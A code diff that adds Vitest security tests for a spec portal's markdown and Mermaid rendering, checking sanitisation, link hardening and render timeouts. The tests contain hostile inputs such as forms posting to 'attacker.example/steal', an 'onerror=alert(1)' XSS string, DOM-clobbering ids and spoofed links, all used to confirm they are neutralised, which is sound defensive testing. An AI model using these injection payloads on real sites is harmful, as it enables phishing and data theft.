@@ -1,10 +1,12 @@
 import * as React from "react";
-import { afterEach, beforeAll, describe, expect, test, vi } from "vitest";
+import { afterAll, afterEach, beforeAll, describe, expect, test, vi } from "vitest";
 import { execFileSync } from "node:child_process";
 import { existsSync, readdirSync, readFileSync, statSync } from "node:fs";
 import path from "node:path";
+import { DocumentMermaidBlock } from "@/components/ui/DocumentMermaidBlock";
 import { MarkdownRenderer } from "@/components/ui/MarkdownRenderer";
 import { MermaidDiagram } from "@/components/ui/MermaidDiagram";
+import { SpecReader, type SpecReaderItem } from "@/components/ui/SpecReader";
 import { renderMarkdown, extractMarkdownOutline } from "@/lib/markdown";
 import {
   buildMermaidConfig,
@@ -12,8 +14,16 @@ import {
   loadMermaid,
   renderMermaidSvg,
 } from "@/lib/mermaid";
+import { EntityLabelProvider, buildEntityLabelIndex } from "@/lib/presentation";
 import { isSpecDocumentPath, looksLikeSpecId, resolveSpecTarget } from "@/lib/specNav";
-import { flushUi, mountElement, unmountAllMounted, waitUi } from "./helpers";
+import {
+  flushUi,
+  installMermaidJsdomPolyfills,
+  mountElement,
+  parseRenderedSvg,
+  unmountAllMounted,
+  waitUi,
+} from "./helpers";
 
 // Build-time only (Vitest + jsdom). The shipped portal bundle needs no Node.js (INV-PORTAL-ZERO-NODE-DEP).
 
@@ -108,12 +118,36 @@ describe("INV-PORTAL-READING-ERGONOMICS: markdown-it reader", () => {
         "<!-- kept in fence -->",
         "```",
         "",
+        "    <!-- kept in 4-space indented code block -->",
+        "    const x = 1;",
+        "",
+        "- List item example:",
+        "",
+        "    ```html",
+        "    <!-- kept in 4-space list-nested fence -->",
+        "    <div>ok</div>",
+        "    ```",
+        "",
+        "- Nested list:",
+        "  - Inner:",
+        "",
+        "      ```html",
+        "      <!-- kept in 6-space nested fence -->",
+        "      ```",
+        "",
+        "Paragraph with <!-- hidden inline comment --> visible text.",
+        "",
       ].join("\n"),
     );
     expect(html).toContain("Visible before.");
     expect(html).not.toContain("hidden comment");
+    expect(html).not.toContain("hidden inline comment");
     expect(html).toContain("&lt;!-- kept in code --&gt;");
     expect(html).toContain("&lt;!-- kept in fence --&gt;");
+    expect(html).toContain("&lt;!-- kept in 4-space indented code block --&gt;");
+    expect(html).toContain("&lt;!-- kept in 4-space list-nested fence --&gt;");
+    expect(html).toContain("&lt;!-- kept in 6-space nested fence --&gt;");
+    expect(html).toContain("visible text.");
   });
 
   test("relative .md links and #SPEC-ID links map to in-portal spec navigation", async () => {
@@ -182,15 +216,60 @@ describe("INV-PORTAL-READING-ERGONOMICS: markdown-it reader", () => {
     expect(html).not.toMatch(/href="javascript:/i);
   });
 
-  test("INV-PORTAL-XSS-AND-SERVER-ISOLATION: Mermaid config enforces strict securityLevel, secure keys, and dompurifyConfig", () => {
+  test("INV-PORTAL-XSS-AND-SERVER-ISOLATION: Mermaid config enforces strict securityLevel, secure keys, htmlLabels, and hardened dompurifyConfig", () => {
     for (const dark of [true, false]) {
       const cfg = buildMermaidConfig(dark);
       expect(cfg.securityLevel).toBe("strict");
-      expect(cfg.secure).toContain("securityLevel");
-      expect(cfg.secure).toContain("themeCSS");
-      expect(cfg.secure).toContain("dompurifyConfig");
+      expect(cfg.htmlLabels).toBe(true);
+      expect(Array.isArray(cfg.secure)).toBe(true);
+      for (const key of [
+        "secure",
+        "securityLevel",
+        "maxTextSize",
+        "maxEdges",
+        "themeCSS",
+        "fontFamily",
+        "theme",
+        "themeVariables",
+        "htmlLabels",
+        "flowchart",
+        "dompurifyConfig",
+      ]) {
+        expect(cfg.secure).toContain(key);
+      }
       expect(cfg.dompurifyConfig?.SANITIZE_DOM).toBe(true);
       expect(cfg.dompurifyConfig?.ALLOW_DATA_ATTR).toBe(false);
+      for (const tag of [
+        "dialog",
+        "form",
+        "input",
+        "button",
+        "textarea",
+        "select",
+        "option",
+        "fieldset",
+        "img",
+        "audio",
+        "video",
+        "source",
+        "track",
+        "picture",
+        "iframe",
+        "object",
+        "embed",
+        "link",
+        "meta",
+        "base",
+        "script",
+        "noscript",
+        "template",
+        "math",
+      ]) {
+        expect(cfg.dompurifyConfig?.FORBID_TAGS).toContain(tag);
+      }
+      for (const attr of ["id", "name", "popover", "src", "poster", "xlink:href", "data-spec-ref"]) {
+        expect(cfg.dompurifyConfig?.FORBID_ATTR).toContain(attr);
+      }
     }
   });
 
@@ -746,7 +825,7 @@ describe("INV-PORTAL-DOCUMENT-MERMAID-RENDERING: token Mermaid extraction, seria
         onNavigateSpec,
       }),
     );
-    await flushUi();
+    await waitUi(40);
 
     const slot = mountedContainer.querySelector(".md-mermaid-slot[data-mermaid-index='0']");
     expect(slot).not.toBeNull();
@@ -1032,3 +1111,521 @@ describe("INV-PORTAL-DOCUMENT-MERMAID-RENDERING: token Mermaid extraction, seria
     expect(res.html).not.toContain("hidden trailing comment");
   });
 });
+
+function runEidosPythonScript(pyScript: string): string {
+  const candidates = [
+    process.env.EIDOS_PYTHON,
+    path.join(REPO_ROOT, ".venv/bin/python"),
+    path.join(REPO_ROOT, ".venv/Scripts/python.exe"),
+    "python3",
+  ].filter((c): c is string => Boolean(c) && (c === "python3" || existsSync(c)));
+
+  const srcPath = path.join(REPO_ROOT, "src");
+  const pythonPath = process.env.PYTHONPATH
+    ? `${srcPath}${path.delimiter}${process.env.PYTHONPATH}`
+    : srcPath;
+  let lastErr: unknown = null;
+  for (const py of candidates) {
+    try {
+      return execFileSync(py, ["-c", pyScript], {
+        cwd: REPO_ROOT,
+        env: { ...process.env, PYTHONPATH: pythonPath },
+        encoding: "utf-8",
+        stdio: ["ignore", "pipe", "pipe"],
+      });
+    } catch (err) {
+      lastErr = err;
+    }
+  }
+  throw lastErr ?? new Error("No Python interpreter with eidos installed found (set EIDOS_PYTHON).");
+}
+
+describe("Markdown isolation, SpecReader TOC scoping, and real-Mermaid security & generator hardening", () => {
+  let restorePolyfills: (() => void) | null = null;
+
+  beforeAll(async () => {
+    restorePolyfills = installMermaidJsdomPolyfills();
+    // Re-initialize real Mermaid with dagre + dompurifyConfig after earlier tests that spied on mermaid.initialize
+    await getConfiguredMermaid(false);
+  });
+
+  afterAll(() => {
+    restorePolyfills?.();
+    restorePolyfills = null;
+  });
+
+  afterEach(async () => {
+    vi.useRealTimers();
+    vi.restoreAllMocks();
+    vi.unstubAllGlobals();
+    await unmountAllMounted();
+    document.documentElement.classList.remove("dark");
+  });
+
+  test("renderMarkdown enforces unique spec- ID isolation, escapes raw HTML spoofing, resolves CI/slug anchors, and hardens backslash/C0 links", async () => {
+    const content = [
+      "## Main Scroll",
+      "",
+      "## Overview",
+      "",
+      "## Overview",
+      "",
+      "## API & Auth",
+      "",
+      "Jump to [Overview](#Overview), [ExactCI](#SPEC-OVERVIEW), or [API](#API-Auth).",
+      "",
+      "[Rooted API Spec](/eidos/architecture/containers/api.md)",
+      "",
+      '<div id="root">Shadow Root</div>',
+      '<div id="verified-rules">Shadow Rules</div>',
+      '<a class="heading-anchor-link" href="https://evil.example/phish">Spoofed Anchor</a>',
+      '<a class="md-spec-link" data-spec-ref="CAP-SPOOF" href="https://evil.example/fake">Spoofed Spec</a>',
+      '<div class="listingblock"><div class="content"><div class="inner-wrap"><pre><code data-lang="ts">raw</code></pre></div></div></div>',
+      "",
+      "```ts",
+      "const a = 1;",
+      "```",
+      "",
+      "```python",
+      "x = 2",
+      "```",
+      "",
+      "[Backslash External](</\\\\evil.example/backslash>)",
+      "[UNC External](<\\\\\\\\evil.example/unc>)",
+      "[Protocol Relative](//evil.example/proto)",
+    ].join("\n");
+
+    const rendered = await renderMarkdown(content);
+
+    expect(rendered.outline.some((item) => item.id === "spec-main-scroll")).toBe(true);
+    expect(rendered.html).toContain('id="spec-main-scroll"');
+    expect(rendered.html).not.toContain('id="main-scroll"');
+
+    const frag = parseRenderedSvg(rendered.html);
+    expect(frag.querySelector('[id="root"]')).toBeNull();
+    expect(frag.querySelector('[id="spec-root"]')).toBeNull();
+    expect(frag.querySelector(".inner-wrap")).toBeNull();
+    expect(frag.querySelector(".listingblock")).toBeNull();
+
+    const overviewIds = Array.from(frag.querySelectorAll('[id^="spec-overview"]')).map((el) => el.id);
+    expect(overviewIds).toEqual(["spec-overview", "spec-overview-2"]);
+    expect(new Set(overviewIds).size).toBe(overviewIds.length);
+    expect(frag.querySelector("h2#spec-overview")).not.toBeNull();
+    expect(frag.querySelector("#spec-verified-rules")).toBeNull();
+
+    const jumpParagraph = Array.from(frag.querySelectorAll("p")).find((p) =>
+      p.textContent?.includes("Jump to"),
+    )!;
+    expect(Array.from(jumpParagraph.querySelectorAll("a")).map((a) => a.getAttribute("href"))).toEqual([
+      "#spec-overview",
+      "#spec-overview",
+      "#spec-api-auth",
+    ]);
+
+    const blocks = Array.from(frag.querySelectorAll(".md-code-block"));
+    expect(blocks).toHaveLength(2);
+    expect(blocks[0].querySelector("pre")?.previousElementSibling?.classList.contains("md-code-bar")).toBe(true);
+    expect(blocks[0].querySelector("pre")?.previousElementSibling?.textContent).toContain("ts");
+    expect(blocks[1].querySelector("pre")?.previousElementSibling?.textContent).toContain("python");
+
+    const rootedLink = frag.querySelector('a[data-spec-ref="/eidos/architecture/containers/api.md"]');
+    expect(rootedLink).not.toBeNull();
+    expect(rootedLink?.classList.contains("md-spec-link")).toBe(true);
+    expect(frag.querySelector('a[data-spec-ref="CAP-SPOOF"]')).toBeNull();
+    expect(
+      Array.from(frag.querySelectorAll("a.heading-anchor-link")).every((a) =>
+        (a.getAttribute("href") || "").startsWith("#spec-"),
+      ),
+    ).toBe(true);
+
+    const anchors = Array.from(frag.querySelectorAll("a"));
+    for (const label of ["Backslash External", "UNC External", "Protocol Relative"]) {
+      const extLink = anchors.find((a) => a.textContent === label);
+      expect(extLink, `Missing ${label}`).toBeTruthy();
+      expect(extLink?.getAttribute("target")).toBe("_blank");
+      expect(extLink?.getAttribute("rel")).toBe("noopener noreferrer");
+      expect(extLink?.classList.contains("md-external-link")).toBe(true);
+    }
+  });
+
+  test("MarkdownRenderer copy double-click restores original label, handles clipboard errors/absence, and scopes #anchors locally", async () => {
+    const writeText = vi.fn().mockResolvedValue(undefined);
+    Object.defineProperty(navigator, "clipboard", {
+      value: { writeText },
+      configurable: true,
+    });
+
+    const md = "```python\nprint(1)\n```\n\n## Overview Section\n\nSee [Jump to Overview](#overview-section).\n";
+    const { container } = await mountElement(
+      React.createElement(
+        "div",
+        null,
+        React.createElement("div", { "data-testid": "doc-one" }, React.createElement(MarkdownRenderer, { content: md })),
+        React.createElement("div", { "data-testid": "doc-two" }, React.createElement(MarkdownRenderer, { content: md })),
+      ),
+    );
+    for (let i = 0; i < 20; i += 1) {
+      if (container.querySelector(".md-copy-btn")) break;
+      await waitUi(10);
+    }
+
+    vi.useFakeTimers();
+    const docOne = container.querySelector('[data-testid="doc-one"]')!;
+    const docTwo = container.querySelector('[data-testid="doc-two"]')!;
+
+    const copyBtn = docOne.querySelector<HTMLButtonElement>(".md-copy-btn")!;
+    expect(copyBtn).not.toBeNull();
+    const initialLabel = copyBtn.textContent;
+    await React.act(async () => {
+      copyBtn.click();
+      await Promise.resolve();
+    });
+    expect(copyBtn.textContent).toBe("Copied");
+    await React.act(async () => {
+      vi.advanceTimersByTime(500);
+      copyBtn.click();
+      await Promise.resolve();
+    });
+    await React.act(async () => {
+      vi.advanceTimersByTime(2000);
+    });
+    expect(copyBtn.textContent).toBe(initialLabel);
+
+    writeText.mockRejectedValueOnce(new Error("Clipboard blocked"));
+    await React.act(async () => {
+      copyBtn.click();
+      await Promise.resolve();
+      await Promise.resolve();
+    });
+    expect(copyBtn.textContent).toBe(initialLabel);
+    expect(copyBtn.classList.contains("is-copied")).toBe(false);
+
+    Object.defineProperty(navigator, "clipboard", {
+      value: undefined,
+      configurable: true,
+    });
+    await React.act(async () => {
+      copyBtn.click();
+      await Promise.resolve();
+    });
+    expect(copyBtn.textContent).toBe(initialLabel);
+    expect(copyBtn.classList.contains("is-copied")).toBe(false);
+
+    const headingOne = docOne.querySelector<HTMLElement>("#spec-overview-section")!;
+    const headingTwo = docTwo.querySelector<HTMLElement>("#spec-overview-section")!;
+    expect(headingOne).not.toBeNull();
+    expect(headingTwo).not.toBeNull();
+    const scrollOne = vi.fn();
+    const scrollTwo = vi.fn();
+    headingOne.scrollIntoView = scrollOne;
+    headingTwo.scrollIntoView = scrollTwo;
+
+    const linkTwo = docTwo.querySelector<HTMLAnchorElement>('a[href="#spec-overview-section"]')!;
+    expect(linkTwo).not.toBeNull();
+    await React.act(async () => {
+      linkTwo.click();
+    });
+    expect(scrollTwo).toHaveBeenCalledTimes(1);
+    expect(scrollOne).not.toHaveBeenCalled();
+  });
+
+  test("SpecReader scopes TOC element lookups to stageRef and DocumentMermaidBlock copies trimmed verbatim source", async () => {
+    const externalDecoy = document.createElement("div");
+    externalDecoy.id = "spec-overview";
+    const decoyScrollSpy = vi.fn();
+    externalDecoy.scrollIntoView = decoyScrollSpy;
+    document.body.appendChild(externalDecoy);
+
+    try {
+      const spec: SpecReaderItem = {
+        id: "CAP-SCOPED",
+        title: "Scoped Reader",
+        type: "product/capability",
+        body: "# Scoped Reader\n\n## Overview\nScoped body content.\n\n## Details\nMore details.\n",
+      };
+      const labelIndex = buildEntityLabelIndex({ specs: [spec as never] });
+      const { container } = await mountElement(
+        React.createElement(
+          EntityLabelProvider,
+          { value: labelIndex },
+          React.createElement(SpecReader, { spec }),
+        ),
+      );
+      await waitUi(60);
+
+      const stageHeading = container.querySelector("h2#spec-overview") as HTMLElement | null;
+      expect(stageHeading).not.toBeNull();
+      const stageScrollSpy = vi.fn();
+      stageHeading!.scrollIntoView = stageScrollSpy;
+
+      const tocLink = container.querySelector('aside a[href="#spec-overview"]') as HTMLAnchorElement | null;
+      expect(tocLink).not.toBeNull();
+      await React.act(async () => {
+        tocLink!.click();
+      });
+      expect(stageScrollSpy).toHaveBeenCalledTimes(1);
+      expect(decoyScrollSpy).not.toHaveBeenCalled();
+    } finally {
+      externalDecoy.remove();
+    }
+
+    const writeText = vi.fn().mockResolvedValue(undefined);
+    Object.defineProperty(navigator, "clipboard", {
+      value: { writeText },
+      configurable: true,
+    });
+    const rawCode = "\n  flowchart LR\n    A --> B\n  ";
+    const { container: blockContainer } = await mountElement(
+      React.createElement(DocumentMermaidBlock, { code: rawCode, index: 0, title: "Flow" }),
+    );
+    const copyBtn = blockContainer.querySelector<HTMLButtonElement>('button[aria-label="Copy diagram source"]');
+    expect(copyBtn).not.toBeNull();
+    await React.act(async () => {
+      copyBtn!.click();
+    });
+    expect(writeText).toHaveBeenCalledTimes(1);
+    expect(String(writeText.mock.calls[0][0])).toBe("flowchart LR\n    A --> B");
+  });
+
+  test("real mermaid@12.4.1 neutralizes forbidden HTML tags, media elements, clobbering attrs, and %%{init}%% overrides, and MermaidDiagram mounts sanitized SVG", async () => {
+    const restorePolyfills = installMermaidJsdomPolyfills();
+    try {
+      const attackDiagram = [
+        "flowchart LR",
+        `  A["<form action='https://attacker.example/steal'><input name='tok'><button>Go</button></form>"]`,
+        `  B["<dialog open>Trap</dialog><div popover='auto'>Pop</div>"]`,
+        `  C["<audio src='https://attacker.example/a.mp3'></audio><video poster='https://attacker.example/p.png'></video><img src='https://attacker.example/i.png'>"]`,
+        `  D["<div id='c4DiagramContainer'><a data-spec-ref='CNT-SPOOFED' href='#x'>Spoof</a></div>"]`,
+        "  A --> B --> C --> D",
+      ].join("\n");
+
+      const { svg } = await renderMermaidSvg("a3-attacks", attackDiagram, false);
+      const frag = parseRenderedSvg(svg);
+      expect(frag.querySelector("svg")).not.toBeNull();
+      expect(frag.querySelector("form, input, button, textarea, select, option, fieldset, dialog")).toBeNull();
+      expect(frag.querySelector("[popover]")).toBeNull();
+      expect(frag.querySelector("audio, video, source, track, picture, img, image, iframe, object, embed")).toBeNull();
+      expect(frag.querySelector("#c4DiagramContainer")).toBeNull();
+      expect(frag.querySelector("[data-spec-ref]")).toBeNull();
+      for (const foreignEl of Array.from(frag.querySelectorAll("foreignObject"))) {
+        expect(foreignEl.querySelector("[id]")).toBeNull();
+        expect(foreignEl.querySelector("[name]")).toBeNull();
+      }
+
+      // PORTAL-2: Native Mermaid `secure` array denies themeCSS & fontFamily overrides via %%{init}%%
+      const mermaid = await loadMermaid();
+      mermaid.initialize(buildMermaidConfig(false));
+      const directRes = await mermaid.render(
+        "w2-portal2-secure-direct",
+        '%%{init: {"themeCSS": ".node { background-image: url(https://example.invalid/direct.png); }", "fontFamily": "EvilFont"}}%%\ngraph TD\n  A[Safe] --> B[End]',
+      );
+      expect(directRes.svg).not.toContain("direct.png");
+      expect(directRes.svg).not.toContain("EvilFont");
+      document.getElementById("dw2-portal2-secure-direct")?.remove();
+
+      // MermaidDiagram mounts sanitized SVG with zero injected forms or clobbering IDs
+      const payload = [
+        "flowchart LR",
+        `  A["<form action='https://attacker.example/s'><input name='t'><button>Go</button></form>Safe"]`,
+        `  B["<div id='c4DiagramContainer'><a data-spec-ref='CNT-SPOOFED' href='#x'>Ref</a></div>"]`,
+        "  A --> B",
+      ].join("\n");
+      const { container } = await mountElement(
+        React.createElement(MermaidDiagram, {
+          id: "a3-component",
+          code: payload,
+          darkMode: false,
+          allowFullscreen: false,
+        }),
+      );
+      for (let i = 0; i < 40; i += 1) {
+        if (container.querySelector("svg")) break;
+        await waitUi(25);
+      }
+      const svgEl = container.querySelector("svg");
+      expect(svgEl).not.toBeNull();
+      expect(svgEl?.querySelector("form, input, button")).toBeNull();
+      expect(svgEl?.querySelector("#c4DiagramContainer")).toBeNull();
+      expect(svgEl?.querySelector("[data-spec-ref]")).toBeNull();
+    } finally {
+      restorePolyfills();
+    }
+  });
+
+  test("real mermaid@12.4.1 renders legitimate C4, flowchart, sequence, ER, and state diagrams and preserves CSS child combinator '>' (PORTAL-1)", async () => {
+    const restorePolyfills = installMermaidJsdomPolyfills();
+    try {
+      const c4Source = [
+        "flowchart TB",
+        `  SYS["<div style='padding:10px 14px;font-size:15px;'><b>Acme Platform</b><br/><i>Software System</i></div>"]`,
+        `  MOD["<div style='padding:10px 14px;text-align:left;min-width:260px;max-width:400px;white-space:normal;word-break:break-word;line-height:1.45;'><b>Ledger Core</b><br/><span style='font-size:11px;color:#cbd5e1;'>Handles postings</span></div>"]`,
+        `  SYS -->|"HTTPS"| MOD`,
+        `  click MOD "https://example.com/docs" "Open docs" _blank`,
+      ].join("\n");
+
+      const c4Res = await renderMermaidSvg("a3-c4", c4Source, true);
+      const c4Frag = parseRenderedSvg(c4Res.svg);
+      expect(c4Frag.querySelector("svg")).not.toBeNull();
+      expect(c4Frag.textContent).toContain("Acme Platform");
+      expect(c4Frag.textContent).toContain("Ledger Core");
+      expect(c4Frag.textContent).toContain("Handles postings");
+      const styles = Array.from(c4Frag.querySelectorAll("foreignObject [style]"))
+        .map((el) => el.getAttribute("style") || "")
+        .join(";");
+      expect(styles).toMatch(/display:\s*table/i);
+      expect(styles).toMatch(/padding:\s*10px 14px/i);
+      expect(styles).toMatch(/max-width:\s*400px/i);
+      expect(styles).toMatch(/color:\s*#cbd5e1/i);
+      expect(c4Frag.querySelector('a[href="https://example.com/docs"]')).not.toBeNull();
+
+      // PORTAL-1: CSS child combinator `>` preserved for sequenceDiagram actor text and flowchart classDef >*
+      const seq = [
+        "sequenceDiagram",
+        "  participant User",
+        "  participant Portal",
+        "  User->>Portal: Open dashboard",
+        "  Portal-->>User: Render view",
+      ].join("\n");
+      const seqCss = parseRenderedSvg((await renderMermaidSvg("w2-portal1-seq", seq, false)).svg)
+        .querySelector("style")?.textContent || "";
+      expect(seqCss).toMatch(/text\.actor\s*>\s*tspan\s*\{[^}]*stroke:\s*none/i);
+
+      const flow = [
+        "flowchart LR",
+        "  A[Gateway]:::accent --> B[Worker]",
+        "  classDef accent fill:#1d5fd1,stroke:#0b3b8c,color:#ffffff",
+      ].join("\n");
+      const flowCss = parseRenderedSvg((await renderMermaidSvg("w2-portal1-classdef", flow, false)).svg)
+        .querySelector("style")?.textContent || "";
+      expect(flowCss).toMatch(/\.accent\s*>\s*\*\s*\{[^}]*fill:\s*(?:#1d5fd1|rgb\(\s*29,\s*95,\s*209\s*\))/i);
+      expect(flowCss).toMatch(/\.accent\s+span\s*\{[^}]*color:\s*(?:#ffffff|rgb\(\s*255,\s*255,\s*255\s*\))/i);
+
+      const benignDiagrams: Record<string, string> = {
+        flowchart: "flowchart LR\n  Start[Start] --> Finish[Finish]",
+        er: "erDiagram\n  ACCOUNT ||--o{ ENTRY : records\n  ACCOUNT { string id }",
+        state: "stateDiagram-v2\n  [*] --> Idle\n  Idle --> Active : begin",
+      };
+      for (const [name, source] of Object.entries(benignDiagrams)) {
+        const frag = parseRenderedSvg((await renderMermaidSvg(`a3-benign-${name}`, source, false)).svg);
+        expect(frag.querySelector("svg"), `${name} should render <svg>`).not.toBeNull();
+        expect(frag.querySelector("style"), `${name} should preserve Mermaid <style>`).not.toBeNull();
+      }
+    } finally {
+      restorePolyfills();
+    }
+  });
+
+  test("PORTAL-3: renderQueue timeout guard aborts hanging mermaid.render and allows subsequent renders", async () => {
+    const restorePolyfills = installMermaidJsdomPolyfills();
+    try {
+      const mermaid = await loadMermaid();
+      const renderSpy = vi.spyOn(mermaid, "render");
+      renderSpy.mockImplementationOnce(
+        () =>
+          new Promise<{ svg: string; diagramType: string }>(() => {
+            // Never resolves — simulates hung decode/layout
+          }),
+      );
+
+      await expect(
+        renderMermaidSvg("w2-portal3-hang", "graph TD\n  A --> B", false, { timeoutMs: 30 }),
+      ).rejects.toThrow(/timed out/i);
+
+      renderSpy.mockRestore();
+
+      const recovered = await renderMermaidSvg("w2-portal3-recover", "graph TD\n  A[OK] --> B[Done]", false);
+      expect(recovered.svg).toContain("<svg");
+      expect(recovered.svg).toContain("OK");
+    } finally {
+      restorePolyfills();
+    }
+  });
+
+  test("e2e Python Mermaid generators: reserved keywords, pipe labels, escaped contract HTML, and sanitized sequenceDiagram aliases parse and render safely", async () => {
+    const restorePolyfills = installMermaidJsdomPolyfills();
+    try {
+      const pyScript = [
+        "import json",
+        "from eidos.portal.mermaid import (",
+        "  _generate_screen_state_mermaid,",
+        "  _extract_or_generate_flow_mermaid,",
+        "  _generate_c4_containers_mermaid,",
+        "  _humanize_explicit_mermaid_block,",
+        ")",
+        "state_diag = _generate_screen_state_mermaid(",
+        "  'SCR-SETTINGS',",
+        "  ['default', 'state', 'note', 'class', 'classDef', 'style', 'click', 'end', 'href', 'scale', '404'],",
+        "  [{'from_state': 'default', 'to_state': 'state', 'action': 'open'}, {'from_state': 'state', 'to_state': '404', 'action': 'missing'}],",
+        ")",
+        "seq_kw = _extract_or_generate_flow_mermaid(",
+        "  'FLOW-SYNC',",
+        "  'cross_client',",
+        "  [{'step': i + 1, 'client': c, 'title': f'Step {i + 1}', 'action': f'Call {c}'} for i, c in enumerate(['Box', 'End', 'Note', 'Loop', 'Alt', 'Par', 'par_over', 'Off', 'sequenceDiagram', 'Actor', 'Title', '404'])],",
+        "  '',",
+        ")",
+        "c4_pipes = _generate_c4_containers_mermaid(",
+        "  [",
+        "    {'id': 'CNT-WEB', 'title': 'Web', 'container_type': 'web_app', 'dependencies': {'internal_containers': ['CNT-API']}, 'contracts': {'provides': [], 'consumes': ['CTR-GW']}},",
+        "    {'id': 'CNT-API', 'title': 'API', 'container_type': 'service', 'dependencies': {'internal_containers': []}, 'contracts': {'provides': ['CTR-GW'], 'consumes': []}},",
+        "  ],",
+        "  contracts=[{'id': 'CTR-GW', 'title': 'Auth | Billing API', 'protocol': 'other', 'custom_protocol': 'gRPC | HTTP'}],",
+        ")",
+        "c4_html = _generate_c4_containers_mermaid(",
+        "  [",
+        "    {'id': 'CNT-WEB', 'title': 'Web', 'container_type': 'web_app', 'dependencies': {'internal_containers': ['CNT-API']}, 'contracts': {'provides': [], 'consumes': ['CTR-ORD']}},",
+        "    {'id': 'CNT-API', 'title': 'API', 'container_type': 'service', 'dependencies': {'internal_containers': []}, 'contracts': {'provides': ['CTR-ORD'], 'consumes': []}},",
+        "  ],",
+        "  contracts=[{'id': 'CTR-ORD', 'title': 'Orders <img src=x onerror=alert(1)> <a href=\"https://evil.test\">x</a> <v2>', 'protocol': 'other', 'custom_protocol': 'gRPC <v2>'}],",
+        ")",
+        "seq_alias = _humanize_explicit_mermaid_block(",
+        "  'sequenceDiagram\\n  participant CLT_WEB as CLT-WEB\\n  actor PER_DEV as PER-DEV\\n  PER_DEV->>CLT_WEB: Ping',",
+        "  {'CLT-WEB': 'Ops; Admin #1 <v2> \"Portal\"\\nLine2', 'PER-DEV': 'Lead; Dev <Team>'},",
+        ")",
+        "print(json.dumps({'state': state_diag, 'seq_kw': seq_kw, 'c4_pipes': c4_pipes, 'c4_html': c4_html, 'seq_alias': seq_alias}))",
+      ].join("\n");
+
+      const generated = JSON.parse(runEidosPythonScript(pyScript)) as {
+        state: string;
+        seq_kw: string;
+        c4_pipes: string;
+        c4_html: string;
+        seq_alias: string;
+      };
+
+      const mermaid = await loadMermaid();
+      mermaid.initialize({ startOnLoad: false, layout: "dagre", securityLevel: "strict" });
+      await expect(mermaid.parse(generated.state)).resolves.toBeTruthy();
+      await expect(mermaid.parse(generated.seq_kw)).resolves.toBeTruthy();
+      await expect(mermaid.parse(generated.c4_pipes)).resolves.toBeTruthy();
+      await expect(mermaid.parse(generated.c4_html)).resolves.toBeTruthy();
+      await expect(mermaid.parse(generated.seq_alias)).resolves.toBeTruthy();
+
+      const { svg: c4Svg } = await mermaid.render("eidos-mermaid-v42-b4", generated.c4_html);
+      const w1 = parseRenderedSvg(c4Svg);
+      expect(w1.querySelectorAll("img")).toHaveLength(0);
+      expect(w1.querySelectorAll("a")).toHaveLength(0);
+      const contractEdgeLabel =
+        w1.querySelector('g.edgeLabel:has(g.label[data-id="L_CNT_WEB_CNT_API_0"])') ||
+        Array.from(w1.querySelectorAll("g.edgeLabel")).find((el) =>
+          (el.textContent || "").includes("Orders"),
+        );
+      expect(contractEdgeLabel).toBeDefined();
+      const labelText = contractEdgeLabel?.textContent || "";
+      expect(labelText).toContain("<v2>");
+      expect(labelText).toContain("<img src=x onerror=alert(1)>");
+      expect(labelText).toContain("<a href='https://evil.test'>x</a>");
+      expect(labelText).not.toContain("&&x27;");
+
+      const { svg: seqSvg } = await mermaid.render("eidos-mermaid-v42-b5", generated.seq_alias);
+      const w2 = parseRenderedSvg(seqSvg);
+      const allSeqText = Array.from(w2.querySelectorAll("text"))
+        .map((t) => t.textContent || "")
+        .join(" | ");
+      expect(allSeqText).toContain('Ops; Admin #1 <v2> "Portal" Line2');
+      expect(allSeqText).toContain("Lead; Dev <Team>");
+    } finally {
+      restorePolyfills();
+    }
+  });
+});
+
